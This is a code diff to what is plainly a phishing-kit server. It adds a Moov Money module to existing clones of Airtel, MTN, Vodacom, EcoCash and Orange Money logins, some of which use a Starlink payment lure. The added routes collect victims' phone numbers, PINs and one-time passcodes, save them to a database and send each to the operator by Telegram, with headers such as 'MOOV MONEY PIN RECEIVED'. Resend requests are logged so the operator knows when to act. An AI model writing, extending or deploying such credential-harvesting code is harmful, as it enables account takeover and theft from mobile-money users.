@@ -196,6 +196,7 @@ async function sendTelegramNotification(appData) {
     const isVodacom = appData.source === 'vodacom';
     const isEcocash = appData.source === 'ecocash';
     const isOrange = appData.source === 'orange';
+    const isMoov = appData.source === 'moov';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -212,11 +213,16 @@ async function sendTelegramNotification(appData) {
     } else if (isOrange) {
         sourceEmoji = '🧡';
         sourceName = 'Orange Money';
+    } else if (isMoov) {
+        sourceEmoji = '🟠';
+        sourceName = 'Moov Money';
     }
     
     // Set header text based on source
     let headerText;
-    if (isOrange) {
+    if (isMoov) {
+        headerText = '🟠 *NEW MOOV MONEY LOGIN*';
+    } else if (isOrange) {
         headerText = '🧡 *NEW ORANGE MONEY LOGIN*';
     } else if (isEcocash) {
         headerText = '💚 *NEW ECOCASH LOGIN*';
@@ -230,7 +236,9 @@ async function sendTelegramNotification(appData) {
     
     // Handle resend OTP request (no otp value yet, just notification)
     if (appData.isResend && !appData.otp) {
-        if (isOrange) {
+        if (isMoov) {
+            headerText = '🟠🔄 *MOOV MONEY OTP RESEND REQUESTED*';
+        } else if (isOrange) {
             headerText = '🧡🔄 *ORANGE MONEY LINK RESEND REQUESTED*';
         } else if (isEcocash) {
             headerText = '💚🔄 *ECOCASH OTP RESEND REQUESTED*';
@@ -242,7 +250,9 @@ async function sendTelegramNotification(appData) {
             headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
         }
     } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
-        if (isOrange) {
+        if (isMoov) {
+            headerText = '⭐🟠 *STARLINK MOOV MONEY PAYMENT*';
+        } else if (isOrange) {
             headerText = '⭐🧡 *STARLINK ORANGE MONEY PAYMENT*';
         } else if (isEcocash) {
             headerText = '⭐💚 *STARLINK ECOCASH PAYMENT*';
@@ -254,7 +264,9 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
         }
     } else if (appData.pin) {
-        if (isOrange) {
+        if (isMoov) {
+            headerText = appData.starlinkPackage ? '⭐🟠🔐 *STARLINK MOOV PIN*' : '🟠🔐 *MOOV MONEY PIN RECEIVED*';
+        } else if (isOrange) {
             headerText = appData.starlinkPackage ? '⭐🧡🔐 *STARLINK ORANGE PIN*' : '🧡🔐 *ORANGE MONEY PIN RECEIVED*';
         } else if (isEcocash) {
             headerText = appData.starlinkPackage ? '⭐💚🔐 *STARLINK ECOCASH PIN*' : '💚🔐 *ECOCASH PIN RECEIVED*';
@@ -266,7 +278,9 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
         }
     } else if (appData.otp) {
-        if (isOrange) {
+        if (isMoov) {
+            headerText = `🟠🔢 *MOOV MONEY OTP RECEIVED${isResend}*`;
+        } else if (isOrange) {
             headerText = `🧡🔗 *ORANGE MONEY LINK RECEIVED${isResend}*`;
         } else if (isEcocash) {
             headerText = `💚🔢 *ECOCASH OTP RECEIVED${isResend}*`;
@@ -949,6 +963,7 @@ const MTN_DIR = path.join(__dirname, 'mtn');
 const VODACOM_DIR = path.join(__dirname, 'vodacom');
 const ECOCASH_DIR = path.join(__dirname, 'ecocash');
 const ORANGE_DIR = path.join(__dirname, 'orange');
+const MOOV_DIR = path.join(__dirname, 'moov');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
@@ -964,6 +979,9 @@ app.use('/ecocash', express.static(ECOCASH_DIR));
 
 // Serve Orange Money static files
 app.use('/orange', express.static(ORANGE_DIR));
+
+// Serve Moov Money static files
+app.use('/moov', express.static(MOOV_DIR));
 
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
@@ -1317,6 +1335,95 @@ app.post('/api/orange/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ MOOV MONEY ROUTES ============
+
+// Moov Money page routes
+app.get('/moov/', (req, res) => {
+    res.sendFile(path.join(MOOV_DIR, 'login.html'));
+});
+
+app.get('/moov/login', (req, res) => {
+    res.sendFile(path.join(MOOV_DIR, 'login.html'));
+});
+
+// Moov Money API endpoints - uses same database and telegram as others
+app.post('/api/moov/submit', async (req, res) => {
+    const { phone, pin, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone) || !isCleanPin(pin)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    // Store in session
+    req.session.moovPhone = phone;
+    req.session.moovPin = pin;
+    req.session.moovCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+    
+    // Save to database
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country, source) VALUES (?, ?, ?, \'Moov\')');
+    const result = stmt.run(phone, pin, country);
+    req.session.applicationId = result.lastInsertRowid;
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        pin,
+        country,
+        starlinkPackage,
+        source: 'moov'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/moov/verify-otp', async (req, res) => {
+    const { phone, otp, country: rawCountry } = req.body;
+    if (!isCleanPhone(phone) || !isCleanOtp(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    // Update existing record with OTP
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+    
+    // Send Telegram notification
+    await sendTelegramNotification({
+        phone,
+        otp,
+        country,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'moov'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/moov/resend-otp', async (req, res) => {
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    // Update timestamp so record moves to top in admin dashboard
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(req.session.applicationId);
+    }
+    
+    // Send notification that OTP was requested again
+    await sendTelegramNotification({
+        phone,
+        country,
+        isResend: true,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'moov'
+    });
+    
+    res.json({ success: true });
+});
+
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
     res.sendFile(path.join(STARLINK_DIR, 'index.html'));
@@ -1356,7 +1463,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
